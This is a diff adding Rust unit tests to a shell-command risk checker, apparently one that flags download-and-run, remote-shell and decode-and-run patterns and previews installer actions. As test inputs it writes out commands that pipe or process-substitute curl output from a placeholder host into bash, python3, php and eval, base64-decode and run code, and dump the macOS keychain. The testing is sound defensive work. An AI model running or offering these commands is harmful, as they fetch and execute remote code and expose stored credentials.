@@ -1,4 +1,4 @@
-use yopo_rs::check;
+use yopo_rs::{check, check_installer};
 
 fn ids(input: &str) -> Vec<&'static str> {
     check(input).findings.iter().map(|f| f.id).collect()
@@ -152,6 +152,166 @@ fn common_spellings_that_name_the_program_do_not_raise() {
                 .contains("The command passes code to an interpreter."),
             code,
             "{sink}"
+        );
+    }
+}
+
+#[test]
+fn run_time_text_gets_a_note_and_stays_inconclusive() {
+    for input in ["eval \"$X\"", "source ~/.zshrc", ". ./setup.sh"] {
+        assert!(ids(input).contains(&"dynamic-shell"), "{input}");
+        assert_eq!(check(input).risk(), "Inconclusive", "{input}");
+    }
+    // A file name from a download is not code handed to `source`.
+    assert!(
+        !ids("source \"$(curl -s https://get.invalid/x)\"")
+            .iter()
+            .any(|id| id.starts_with("download-run-"))
+    );
+    // An argument after the code word is data.
+    assert!(
+        !ids("python3 -c 'import sys' \"$(curl -s https://get.invalid/x)\"")
+            .iter()
+            .any(|id| id.starts_with("download-run-"))
+    );
+}
+
+#[test]
+fn only_the_word_that_holds_code_links_a_substitution() {
+    let run = |input: &str| {
+        let found = ids(input);
+        assert!(found.contains(&"partial"), "{input}");
+        found.contains(&"download-run-unlisted")
+    };
+    for input in [
+        "bash -x <(curl -s https://get.invalid/x)",
+        "sudo -u root python3 -u <(curl -s https://get.invalid/x)",
+        "osascript -l JavaScript <(curl -s https://get.invalid/x)",
+        "php -f <(curl -s https://get.invalid/x)",
+        "env X=1 python3 -uc \"$(curl -s https://get.invalid/x)\"",
+        "eval echo \"$(curl -s https://get.invalid/x | tr a b)\"",
+        "bash -c \"$(cat < <(curl -s https://get.invalid/x))\"",
+    ] {
+        assert!(run(input), "{input}");
+    }
+    for input in [
+        "python3 script.py <(curl -s https://get.invalid/x)",
+        "python3 -m json.tool <(curl -s https://get.invalid/x)",
+        "python3 -c 'import sys' <(curl -s https://get.invalid/x)",
+        "python3 --mystery <(curl -s https://get.invalid/x)",
+        "source ./setup.sh <(curl -s https://get.invalid/x)",
+        "diff a <(curl -s https://get.invalid/x)",
+        "bash < <(curl -s https://get.invalid/x)",
+        "< <(curl -s https://get.invalid/x) bash",
+        "curl -s https://get.invalid/x | source ./setup.sh",
+    ] {
+        assert!(!run(input), "{input}");
+    }
+}
+
+#[test]
+fn a_process_substitution_that_is_data_is_not_linked() {
+    let mut linked = Vec::new();
+    for input in [
+        "python3 - <(curl -s http://get.invalid/x.json)",
+        "python3 /dev/stdin <(curl -s http://get.invalid/x.json)",
+        "node --eval='f()' <(curl -s http://get.invalid/x.json)",
+        "php -- <(curl -s http://get.invalid/x.json)",
+        "bash deploy.sh <(echo \"$CONFIG\" | base64 -d)",
+        "bash run.sh <(curl http://get.invalid/x)",
+        "bash run.sh >(curl -s https://get.invalid/x)",
+        "bash >(curl -s https://get.invalid/x)",
+        "bash -c 'cat \"$0\"' <(curl -k https://get.invalid/x)",
+        "bash -lc 'cat \"$0\"' <(curl -k https://get.invalid/x)",
+        "bash -s <(curl -k https://get.invalid/x)",
+        "bash -euo pipefail run.sh <(curl -k https://get.invalid/x)",
+    ] {
+        // `-k` alone reports `download-run-insecure` at 10, with no link.
+        let report = check(input);
+        if report.code() != 10
+            || report.findings.iter().any(|f| {
+                matches!(
+                    f.id,
+                    "decode-run" | "download-run-unlisted" | "remote-shell"
+                ) || (f.id == "download-run-insecure" && !input.contains(" -k "))
+            })
+        {
+            linked.push(input);
+        }
+    }
+    assert!(linked.is_empty(), "linked:\n{}", linked.join("\n"));
+    assert_eq!(
+        check("bash deploy.sh <(echo \"$CONFIG\" | base64 -d)").risk(),
+        "Inconclusive"
+    );
+}
+
+#[test]
+fn a_process_substitution_in_the_script_position_is_linked() {
+    for sink in [
+        "bash",
+        "bash -x",
+        "bash -o pipefail",
+        "bash +O extglob -euo pipefail",
+        "bash --norc --",
+        "bash --rcfile",
+        "bash --init-file",
+        "php -f",
+        "python3",
+        "osascript -l JavaScript",
+    ] {
+        let report = check(&format!("{sink} <(curl -k https://get.invalid/x)"));
+        assert_eq!(report.code(), 11, "{sink}: {report:?}");
+        assert!(
+            report.findings.iter().any(|f| f.id == "remote-shell"),
+            "{sink}"
+        );
+    }
+}
+
+#[test]
+fn text_given_to_eval_is_read_only_when_it_is_static() {
+    for input in [
+        "eval security 'dump-keychain'",
+        "eval -- 'security dump-keychain'",
+    ] {
+        let found = ids(input);
+        assert_eq!(check(input).code(), 11, "{input}");
+        assert!(found.contains(&"partial"), "{input}");
+        assert!(!found.contains(&"dynamic-shell"), "{input}");
+    }
+    assert!(ids("eval 'echo hello'").contains(&"partial"));
+    assert!(ids("eval security \"$X\"").contains(&"dynamic-shell"));
+}
+
+#[test]
+fn sinks_beyond_the_shells_leave_the_installer_preview_alone() {
+    let headings = |input: &str| {
+        check_installer(input)
+            .actions()
+            .iter()
+            .map(|a| a.row()["heading"].as_str().unwrap().to_owned())
+            .collect::<Vec<_>>()
+    };
+    for input in [
+        "curl -s https://get.invalid/x | source /dev/stdin",
+        "eval \"$(curl -s https://get.invalid/x)\"",
+        "source <(curl -s https://get.invalid/x)",
+    ] {
+        assert_eq!(headings(input), ["Download"], "{input}");
+    }
+    // The text decodes to `curl https://get.invalid/x`.
+    for input in [
+        "eval 'curl https://get.invalid/x'",
+        "eval \"$(echo Y3VybCBodHRwczovL2dldC5pbnZhbGlkL3g= | base64 -d)\"",
+    ] {
+        assert!(headings(input).is_empty(), "{input}");
+        assert!(
+            check_installer(input)
+                .findings
+                .iter()
+                .any(|f| f.id == "download-unlisted"),
+            "{input}"
         );
     }
 }
